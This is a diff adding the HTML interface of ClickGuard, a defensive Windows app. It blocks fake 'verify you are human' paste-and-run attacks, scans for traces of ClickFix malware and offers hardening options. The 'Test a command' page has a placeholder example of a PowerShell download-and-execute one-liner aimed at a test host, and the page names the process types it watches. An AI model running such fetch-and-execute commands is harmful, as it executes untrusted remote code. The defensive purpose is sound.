@@ -1,0 +1,192 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>ClickGuard</title>
+  <link rel="stylesheet" href="style.css" />
+</head>
+<body>
+  <aside class="sidebar">
+    <div class="brand">
+      <svg viewBox="0 0 24 24" class="logo" aria-hidden="true"><path d="M12 2 4 5v6c0 5 3.4 9.4 8 11 4.6-1.6 8-6 8-11V5l-8-3Z"/><path d="m8.5 12 2.5 2.5 4.5-5" class="tick"/></svg>
+      <span>ClickGuard</span>
+    </div>
+    <nav>
+      <button data-page="dashboard" class="active">Dashboard</button>
+      <button data-page="scan">Scan &amp; Clean</button>
+      <button data-page="protect">Hardening</button>
+      <button data-page="activity">Activity</button>
+      <button data-page="test">Test a command</button>
+      <button data-page="settings">Trusted domains</button>
+    </nav>
+    <div class="sidebar-foot">
+      <div id="admin-badge" class="badge">checking…</div>
+      <button id="btn-admin" class="link hidden">Restart as administrator</button>
+    </div>
+  </aside>
+
+  <main>
+    <!-- DASHBOARD -->
+    <section id="page-dashboard" class="page active">
+      <header class="hero" id="hero">
+        <div class="hero-icon" id="hero-icon"></div>
+        <div>
+          <h1 id="hero-title">Checking protection…</h1>
+          <p id="hero-sub">ClickGuard blocks fake “verify you are human” paste-and-run attacks.</p>
+        </div>
+      </header>
+      <p id="guard-error" class="banner danger hidden"></p>
+
+      <div class="grid">
+        <div class="card">
+          <h2>Real-time protection</h2>
+          <label class="switch-row">
+            <div><b>Clipboard guard</b><small>Replaces malicious commands a web page copies to your clipboard.</small></div>
+            <input type="checkbox" id="t-clipboard" /><span class="switch"></span>
+          </label>
+          <label class="switch-row">
+            <div><b>Process guard</b><small>Watches PowerShell, cmd, mshta, Deno and other tools as they start.</small></div>
+            <input type="checkbox" id="t-process" /><span class="switch"></span>
+          </label>
+          <label class="switch-row">
+            <div><b>Stop malicious processes</b><small>Kill critical detections and everything they started. Off = alert only.</small></div>
+            <input type="checkbox" id="t-kill" /><span class="switch"></span>
+          </label>
+        </div>
+
+        <div class="card">
+          <h2>Microsoft Defender</h2>
+          <div id="def-status" class="kv"><span class="muted">Loading…</span></div>
+          <div id="def-threats"></div>
+          <div class="row gap">
+            <button class="btn" id="btn-def-quick">Quick scan</button>
+            <button class="btn ghost" id="btn-def-full">Full scan</button>
+            <button class="btn ghost" id="btn-def-offline">Offline scan…</button>
+          </div>
+          <p class="muted small" id="def-msg"></p>
+        </div>
+
+        <div class="card">
+          <h2>Hardening</h2>
+          <ul class="checklist" id="harden-summary"></ul>
+          <button class="btn ghost" data-goto="protect">Manage</button>
+        </div>
+
+        <div class="card">
+          <h2>Recent activity</h2>
+          <ul class="events compact" id="dash-events"></ul>
+          <button class="btn ghost" data-goto="activity">View all</button>
+        </div>
+      </div>
+    </section>
+
+    <!-- SCAN -->
+    <section id="page-scan" class="page">
+      <div class="page-head">
+        <div>
+          <h1>Scan &amp; Clean</h1>
+          <p class="muted">Finds traces of ClickFix malware: running payloads, autoruns, scheduled tasks, Defender alerts, Deno loader, Win+R and PowerShell history, PowerShell logs.</p>
+        </div>
+        <button class="btn primary" id="btn-scan">Scan now</button>
+      </div>
+      <p id="scan-ran" class="banner danger hidden">
+        <b>Malware already ran on this PC.</b> Cleaning removes what it left behind, but anything it stole is gone.
+        From another device: change passwords and sign out of every session, rotate API keys and tokens, then run a Defender Offline scan.
+      </p>
+      <div id="scan-empty" class="empty">Run a scan to check this PC.</div>
+      <table id="scan-table" class="findings hidden">
+        <thead><tr><th></th><th>Severity</th><th>Area</th><th>Finding</th><th>Action</th></tr></thead>
+        <tbody></tbody>
+      </table>
+      <div id="clean-bar" class="clean-bar hidden">
+        <label class="inline"><input type="checkbox" id="c-defender" checked /> Run a Defender quick scan afterwards</label>
+        <span class="muted small">Everything is backed up before it is changed.</span>
+        <button class="btn danger" id="btn-clean">Clean selected</button>
+      </div>
+      <div id="clean-report" class="card hidden"></div>
+    </section>
+
+    <!-- HARDENING -->
+    <section id="page-protect" class="page">
+      <div class="page-head">
+        <div>
+          <h1>Hardening</h1>
+          <p class="muted">Close the doors ClickFix attacks use. Each change can be undone.</p>
+        </div>
+      </div>
+      <div class="stack">
+        <div class="card harden-row" data-key="run_dialog">
+          <div><b>Disable the Win+R Run dialog</b><small>The #1 way these attacks get you to run a command. Takes effect after you sign out. Open PowerShell from Start instead.</small></div>
+          <span class="pill" data-state></span>
+          <button class="btn" data-apply>Apply</button><button class="btn ghost" data-revert>Undo</button>
+        </div>
+        <div class="card harden-row" data-key="logging">
+          <div><b>PowerShell script block logging</b><small>Records every script that runs, so the scanner can see what happened. Needs administrator.</small></div>
+          <span class="pill" data-state></span>
+          <button class="btn" data-apply>Apply</button><button class="btn ghost" data-revert>Undo</button>
+        </div>
+        <div class="card harden-row" data-key="autostart">
+          <div><b>Start ClickGuard at login</b><small>Protection runs in the tray from the moment you sign in.</small></div>
+          <span class="pill" data-state></span>
+          <button class="btn" data-apply>Apply</button><button class="btn ghost" data-revert>Undo</button>
+        </div>
+      </div>
+      <ul class="results" id="harden-results"></ul>
+    </section>
+
+    <!-- ACTIVITY -->
+    <section id="page-activity" class="page">
+      <div class="page-head">
+        <div>
+          <h1>Activity</h1>
+          <p class="muted">Everything ClickGuard detected, blocked or cleaned.</p>
+        </div>
+        <div class="row gap">
+          <button class="btn ghost" id="btn-open-dir">Open data folder</button>
+        </div>
+      </div>
+      <div class="card" id="blocked-card">
+        <h2>Last blocked clipboard text</h2>
+        <pre id="last-blocked" class="code muted">Nothing blocked yet.</pre>
+        <button class="btn ghost" id="btn-release">Put it back on the clipboard…</button>
+      </div>
+      <ul class="events" id="all-events"></ul>
+    </section>
+
+    <!-- TEST -->
+    <section id="page-test" class="page">
+      <div class="page-head">
+        <div>
+          <h1>Test a command</h1>
+          <p class="muted">Paste any command a website asked you to run. Nothing is executed. This only checks the text.</p>
+        </div>
+      </div>
+      <textarea id="test-input" rows="5" spellcheck="false" placeholder="e.g.  iwr https://test.invalid/x | iex"></textarea>
+      <div class="row gap">
+        <button class="btn primary" id="btn-check">Check</button>
+        <button class="btn ghost" id="btn-sample">Load a safe sample</button>
+      </div>
+      <div id="test-result"></div>
+    </section>
+
+    <!-- SETTINGS -->
+    <section id="page-settings" class="page">
+      <div class="page-head">
+        <div>
+          <h1>Trusted domains</h1>
+          <p class="muted">Installer domains you use on purpose (for example <code>get.scoop.sh</code>). Download-and-run commands from these are not blocked. Fake-verification tricks are always blocked.</p>
+        </div>
+      </div>
+      <div class="row gap">
+        <input id="allow-input" placeholder="get.scoop.sh" />
+        <button class="btn" id="btn-allow">Trust domain</button>
+      </div>
+      <ul class="allow" id="allow-list"></ul>
+    </section>
+  </main>
+
+  <div id="toast" class="toast hidden"></div>
+  <script src="app.js"></script>
+</body>
+</html>
